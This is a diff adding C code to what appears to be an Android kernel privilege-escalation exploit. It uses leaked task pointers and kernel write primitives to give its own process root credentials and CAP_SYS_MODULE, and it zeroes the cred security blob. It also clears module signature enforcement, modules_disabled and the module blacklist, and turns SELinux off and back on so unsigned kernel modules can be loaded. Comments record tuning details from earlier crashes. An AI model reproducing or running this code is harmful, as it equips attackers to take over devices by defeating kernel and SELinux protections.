@@ -991,6 +991,117 @@ int slide_run_simple_root(void) {
   return 0;
 }
 
+/* P50-style KernelSU load prep: work on OUR OWN cred (private after the
+ * simple-root setresuid commit) instead of init_cred:
+ *   1. uid/gid -> 0 (leaf) + setresuid(0,0,0) commits a private cred copy
+ *   2. cap_effective = a pointer value carrying CAP_SYS_MODULE (bit 16) and
+ *      CAP_DAC_OVERRIDE (bit 1)  -> capable(CAP_SYS_MODULE) passes
+ *   3. cred->security -> zero blob (sid=0): every LSM check moves to the
+ *      never-used AVC key (0,0,tclass) -> miss -> security_compute_av() with
+ *      initialized==0 -> allowed=0xffffffff.
+ *      Needed because avc_denied() is hard-coded to enforcing when
+ *      CONFIG_SECURITY_SELINUX_DEVELOP is off, so the (kernel,kernel,
+ *      capability) deny cached while SELinux was initialised survives the
+ *      initialized=0 relax and keeps init_module() at EPERM. */
+int slide_run_ksu_cred_prep(void) {
+  const uint64_t comm_want = 0x636f6c74736f6867ULL; /* "ghostloc" */
+  char self_comm[16] = {0};
+  (void)prctl(PR_GET_NAME, self_comm, 0, 0, 0);
+  g_opts.hold = 0;
+  g_opts.detach = 1;
+
+  (void)perf_leak_task();
+  if (!perf_task_ncand) {
+    pr_warning("ksucred: no task candidates leaked\n");
+    return 0;
+  }
+  pr_info("ksucred: probing %d task candidate(s), uid=%d\n", perf_task_ncand,
+          (int)getuid());
+
+  for (int i = 0; i < perf_task_ncand; i++) {
+    uint64_t task = perf_task_cand[i];
+    uint64_t comm = 0;
+    if (!slide_read8(task + SLIDE_TASK_COMM_OFF, &comm) ||
+        comm != comm_want) {
+      continue;
+    }
+    (void)prctl(PR_SET_NAME, self_comm, 0, 0, 0);
+
+    uint64_t cred = 0;
+    if (!slide_read8(task + SLIDE_TASK_CRED_OFF, &cred)) {
+      pr_warning("ksucred: cred read failed\n");
+      return 0;
+    }
+    (void)prctl(PR_SET_NAME, self_comm, 0, 0, 0);
+    if (cred < 0xffffff8000000000ULL || (cred & 7)) {
+      continue;
+    }
+
+    struct write_test uid = {
+      .name = "ksucred-uid-gid",
+      .shape = SHAPE_LEAF,
+      .target = cred + SLIDE_CRED_UID_OFF,
+    };
+    if (!run_spec(&uid)) {
+      pr_warning("ksucred: uid/gid write failed\n");
+      continue;
+    }
+
+    errno = 0;
+    long sr = syscall(SYS_setresuid, 0, 0, 0);
+    int se = errno;
+    if (sr != 0 || getuid() != 0 || geteuid() != 0) {
+      pr_warning("ksucred: setresuid rc=%ld errno=%d uid=%d\n", sr, se,
+                 (int)getuid());
+      continue;
+    }
+
+    /* setresuid committed a private cred: read its pointer again. */
+    uint64_t cred2 = 0;
+    if (!slide_read8(task + SLIDE_TASK_CRED_OFF, &cred2)) {
+      pr_warning("ksucred: cred2 read failed\n");
+      return 0;
+    }
+    (void)prctl(PR_SET_NAME, self_comm, 0, 0, 0);
+    if (cred2 < 0xffffff8000000000ULL || (cred2 & 7)) {
+      pr_warning("ksucred: bad cred2=%016llx\n", (unsigned long long)cred2);
+      return 0;
+    }
+    pr_info("ksucred: task=%016llx cred=%016llx cred2=%016llx\n",
+            (unsigned long long)task, (unsigned long long)cred,
+            (unsigned long long)cred2);
+
+    struct write_test cap = {
+      .name = "ksucred-cap-effective",
+      .shape = SHAPE_POINTER,
+      .value = canon_addr(SLIDE_KSU_CAP_VALUE_IMAGE),
+      .target = cred2 + SLIDE_CRED_CAP_EFFECTIVE_OFF,
+    };
+    if (!run_spec(&cap)) {
+      pr_warning("ksucred: cap_effective write failed\n");
+      return 0;
+    }
+
+    struct write_test sec = {
+      .name = "ksucred-sec-zero-blob",
+      .shape = SHAPE_POINTER,
+      .value = canon_addr(SLIDE_SEC_ZERO_BLOB_IMAGE),
+      .target = cred2 + SLIDE_CRED_SECURITY_OFF,
+    };
+    if (!run_spec(&sec)) {
+      pr_warning("ksucred: security write failed\n");
+      return 0;
+    }
+
+    pr_success("ksucred: cred2=%016llx cap_eff+security prepared (uid=%d)\n",
+               (unsigned long long)cred2, (int)getuid());
+    return 1;
+  }
+
+  pr_warning("ksucred: no confirmed task\n");
+  return 0;
+}
+
 int slide_run_escalate(void) {
   uint64_t init_cred = canon_addr(SLIDE_INIT_CRED_IMAGE);
   const uint64_t comm_want = 0x636f6c74736f6867ULL; /* "ghostloc" (LE) */
@@ -1077,6 +1188,99 @@ int slide_run_harden(void) {
   } else {
     pr_warning("harden: panic_on_oops write failed (continuing)\n");
   }
+  return ok;
+}
+
+/* Module signature enforcement: CONFIG_MODULE_SIG_FORCE=y rejects unsigned
+ * modules with ENOKEY while sig_enforce == 1.  Leaf-zero it (4-byte bool). */
+int slide_run_sigoff(void) {
+  struct write_test z = {
+    .name = "sig-enforce-zero",
+    .shape = SHAPE_LEAF,
+    .target = canon_addr(SLIDE_SIG_ENFORCE_IMAGE),
+  };
+  int ok = run_spec(&z);
+  if (ok) {
+    pr_success("sigoff: sig_enforce == 0\n");
+  } else {
+    pr_warning("sigoff: sig_enforce write failed\n");
+  }
+  return ok;
+}
+
+/* Everything init_module() needs cleared, done while the process still has
+ * the shell SID (after escalate it is u:r:kernel:s0 and cannot log):
+ *   - sig_enforce = 0          (CONFIG_MODULE_SIG_FORCE rejects unsigned)
+ *   - modules_disabled = 0     (may_init_module -> EPERM when 1)
+ *   - module_blacklist = NULL  (load_module -> EPERM when the name matches) */
+int slide_run_insmod_prep(void) {
+  static const struct {
+    const char *name;
+    uint64_t image;
+  } preps[] = {
+    { "sig-enforce-zero", SLIDE_SIG_ENFORCE_IMAGE },
+    { "modules-disabled-zero", SLIDE_MODULES_DISABLED_IMAGE },
+    { "module-blacklist-null", SLIDE_MODULE_BLACKLIST_IMAGE },
+    /* SELinux: initialized=0 makes security_compute_av() return allow-all,
+       so capable(CAP_SYS_MODULE) passes even without SELINUX_DEVELOP.
+       (Do NOT zero avc_cache_threshold: that made avc node alloc fail and
+       killed zygote's selinux_android_setcontext last time.) */
+    { "selinux-initialized-zero", SLIDE_SELINUX_STATE_INITIALIZED_IMAGE },
+  };
+  int all = 1;
+  for (size_t i = 0; i < sizeof(preps) / sizeof(preps[0]); i++) {
+    struct write_test z = {
+      .name = preps[i].name,
+      .shape = SHAPE_LEAF,
+      .target = canon_addr(preps[i].image),
+    };
+    int ok = run_spec(&z);
+    if (ok) {
+      pr_success("insmod-prep: %s ok\n", preps[i].name);
+    } else {
+      pr_warning("insmod-prep: %s write failed\n", preps[i].name);
+    }
+    all &= ok;
+  }
+  /* Readback: the leaf "ok" only means the boot_id readback worked, so check
+     that modules_disabled really is 0.  The read8 side effect stores the uuid
+     .data slot address at target+8 (= module_blacklist), so zero it again
+     right after.  (Do NOT read sig_enforce: its +8 is module_notify_list.) */
+  uint64_t md = 0;
+  if (slide_read8(canon_addr(SLIDE_MODULES_DISABLED_IMAGE), &md)) {
+    pr_info("insmod-prep: modules_disabled readback=%016llx\n",
+            (unsigned long long)md);
+  }
+  struct write_test z2 = {
+    .name = "module-blacklist-null-2",
+    .shape = SHAPE_LEAF,
+    .target = canon_addr(SLIDE_MODULE_BLACKLIST_IMAGE),
+  };
+  all &= run_spec(&z2);
+  return all;
+}
+
+/* Undo the initialized=0 relax after the module is in: zygote's
+ * selinux_android_setcontext() fails while it is 0 (system_server dies on
+ * the next app fork).  The pointer shape stores the value at target, so use
+ * a kernel address whose low byte is 0x01 (a .bss scratch spot) to make
+ * selinux_state.initialized = 1 again.  That also spills the pointer's other
+ * bytes over policycap[0..6]; a leaf zero at +3 clears them. */
+#define SLIDE_SELINUX_RESTORE_VALUE 0xffffff800ab5c501ULL
+int slide_run_selinux_restore(void) {
+  struct write_test r = {
+    .name = "selinux-initialized-restore",
+    .shape = SHAPE_POINTER,
+    /* runtime (slid) address: the pointer shape also stores target at
+       value+8, so value must be a mapped, writable kernel address. */
+    .value = canon_addr(SLIDE_SELINUX_RESTORE_VALUE),
+    .target = canon_addr(SLIDE_SELINUX_STATE_INITIALIZED_IMAGE),
+  };
+  int ok = run_spec(&r);
+  /* The write also spills the pointer's other bytes over policycap[0..6]
+     (all non-zero => those policy capabilities become enabled).  Same
+     residue as the P50 chain accepts; do NOT try to clear it with another
+     walk: after initialized=1 our sid=0 cred can no longer run the exploit. */
   return ok;
 }
 
